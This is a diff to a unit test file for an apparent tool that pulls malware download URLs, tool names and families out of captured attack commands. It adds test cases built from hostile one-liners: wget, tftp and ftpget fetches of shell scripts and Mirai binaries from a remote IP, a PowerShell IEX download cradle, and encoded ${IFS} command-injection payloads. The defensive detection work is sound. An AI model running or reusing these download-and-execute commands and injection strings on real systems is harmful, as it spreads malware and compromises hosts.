@@ -31,6 +31,17 @@ class RealPayloadTests(unittest.TestCase):
                          ["http://45.9.148.5/mirai.arm7"])
         self.assertEqual(extract("busybox wget http://45.9.148.5/mirai.arm7")[0].family, "Mirai")
 
+    def test_the_tool_that_fetched_it_is_kept(self):
+        self.assertEqual(extract("cd /tmp; wget http://45.9.148.5/a.sh")[0].tool, "wget")
+        self.assertEqual(extract("/x?cmd=curl -s https://45.9.148.5/b")[0].tool, "curl")
+        self.assertEqual(extract(decode("/x?c=/bin/busybox${IFS}wget${IFS}http://45.9.148.5/m"))[0].tool, "busybox wget")
+        self.assertEqual(extract("tftp -g -r bins.sh 45.9.148.5")[0].tool, "tftp")
+        self.assertEqual(extract("ftpget 45.9.148.5 a.sh a.sh")[0].tool, "ftpget")
+        self.assertEqual(extract("IEX (New-Object Net.WebClient).DownloadString('http://45.9.148.5/p.ps1')")[0].tool,
+                         "powershell")
+        self.assertEqual(clean("http://45.9.148.5/a").tool, "")
+        self.assertEqual(clean("http://45.9.148.5/a", "<B>ad tool name that is far too long").tool, "bad tool name that is fa")
+
     def test_a_payload_encoded_twice(self):
         self.assertEqual(urls(decode("/x?c=wget%2520http%253A%252F%252F45.9.148.5%252Fa.sh")), ["http://45.9.148.5/a.sh"])
 
@@ -89,7 +100,8 @@ class WhatIsNotADropperTests(unittest.TestCase):
 class CanonicalFormTests(unittest.TestCase):
     def test_scheme_and_host_are_lower_case_and_default_ports_drop(self):
         self.assertEqual(clean("HTTP://EXAMPLE.ORG:80/Path?Q=1#frag").url, "http://example.org/Path?Q=1")
-        self.assertEqual(clean("https://example.org:443").url, "https://example.org/")
+        self.assertEqual(clean("https://example.org:443/a.sh").url, "https://example.org/a.sh")
+        self.assertIsNone(clean("https://example.org:443"))          # no file: a reachability check
         self.assertEqual(clean("http://example.org:8080/a").url, "http://example.org:8080/a")
 
     def test_credentials_and_quotes_are_stripped(self):
